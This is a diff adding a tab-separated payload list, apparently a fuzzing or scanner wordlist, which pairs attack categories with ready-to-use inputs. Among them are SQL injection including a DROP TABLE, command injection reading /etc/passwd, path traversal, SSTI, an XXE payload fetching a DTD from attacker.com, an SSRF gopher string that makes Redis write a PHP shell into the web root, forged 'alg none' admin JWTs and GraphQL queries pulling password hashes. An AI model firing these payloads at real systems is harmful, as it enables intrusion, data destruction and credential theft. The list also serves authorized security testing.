@@ -1,0 +1,92 @@
+sql_injection	'
+sql_injection	' OR '1'='1
+sql_injection	' OR 1=1--
+sql_injection	'; DROP TABLE users--
+sql_injection	1' AND '1'='1
+sql_injection	1 OR 1=1
+sql_injection	admin'--
+sql_injection	' UNION SELECT NULL--
+sql_injection	1' WAITFOR DELAY '0:0:5'--
+sql_injection	1' AND SLEEP(5)--
+sql_injection	1' AND (SELECT COUNT(*) FROM information_schema.tables) > 0--
+xss	<script>alert(1)</script>
+xss	<img src=x onerror=alert(1)>
+xss	<svg onload=alert(1)>
+xss	javascript:alert(1)
+xss	<iframe src=javascript:alert(1)>
+xss	'><img src=x onerror=alert(1)>
+xss	"><script>alert(1)</script>
+xss	${alert(1)}
+xss	{{7*7}}
+command_injection	; ls
+command_injection	| ls
+command_injection	& ls
+command_injection	`ls`
+command_injection	$(ls)
+command_injection	
+ls
+command_injection	; cat /etc/passwd
+command_injection	| whoami
+command_injection	& id
+command_injection	`id`
+path_traversal	../../../etc/passwd
+path_traversal	..\..\..\windows\system32\drivers\etc\hosts
+path_traversal	....//....//....//etc/passwd
+path_traversal	..%2F..%2F..%2Fetc%2Fpasswd
+path_traversal	%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+ssti	{{7*7}}
+ssti	${7*7}
+ssti	<%= 7*7 %>
+ssti	#{7*7}
+ssti	{{config}}
+ssti	{{''.__class__.__mro__[2].__subclasses__()}}
+xxe	<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><data>&xxe;</data>
+xxe	<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://attacker.com/evil.dtd">]>
+idor	1
+idor	2
+idor	3
+idor	0
+idor	-1
+idor	999999
+idor	admin
+idor	root
+idor	user1
+idor	user2
+idor	../..
+idor	%2e%2e%2f
+race_condition	1
+race_condition	2
+race_condition	3
+race_condition	10
+race_condition	100
+parameter_pollution	id=1&id=2
+parameter_pollution	id=1&id=1
+parameter_pollution	id=1;id=2
+parameter_pollution	id=1%26id=2
+mass_assignment	role=admin
+mass_assignment	is_admin=true
+mass_assignment	admin=true
+mass_assignment	privilege=1
+mass_assignment	role=user&role=admin
+mass_assignment	user[role]=admin
+mass_assignment	user[admin]=1
+ssrf	http://127.0.0.1
+ssrf	http://localhost
+ssrf	http://[::1]
+ssrf	http://169.254.169.254/latest/meta-data/
+ssrf	http://0.0.0.0
+ssrf	file:///etc/passwd
+ssrf	dict://127.0.0.1:11211/stat
+ssrf	gopher://127.0.0.1:6379/_*1%0d%0a$8%0d%0aflushall%0d%0a*3%0d%0a$3%0d%0aset%0d%0a$1%0d%0a1%0d%0a$18%0d%0a%0a%0a%3c%3fphp%20phpinfo()%3b%3f%3e%0a%0a%0d%0a*4%0d%0a$6%0d%0aconfig%0d%0a$3%0d%0aset%0d%0a$3%0d%0adir%0d%0a$14%0d%0a/var/www/html/%0d%0a*4%0d%0a$6%0d%0aconfig%0d%0a$3%0d%0aset%0d%0a$10%0d%0adbfilename%0d%0a$9%0d%0ashell.php%0d%0a*1%0d%0a$4%0d%0asave%0d%0a%0a
+ssrf	http://127.0.0.1.nip.io
+ssrf	http://2130706433/
+jwt	eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkpvaG4gRG9lIiwiaWF0IjoxNTE2MjM5MDIyLCJyb2xlIjoiYWRtaW4ifQ.
+jwt	eyJhbGciOiJub25lIn0.eyJyb2xlIjoiYWRtaW4ifQ.
+jwt	eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiYWRtaW4ifQ.signature_using_public_key_as_secret
+jwt	header.payload.
+jwt	header.payload
+graphql	fragment a on __Schema{directives{name}} query{__schema{...a}}
+graphql	query{__schema{types{name,fields{name,description}}}}
+graphql	mutation{updateProfile(input:{role:"ADMIN"}){user{id,role}}}
+graphql	query{users(limit:1000){id,name}}
+graphql	query{user(id:"1"){id,name,email,passwordHash}}
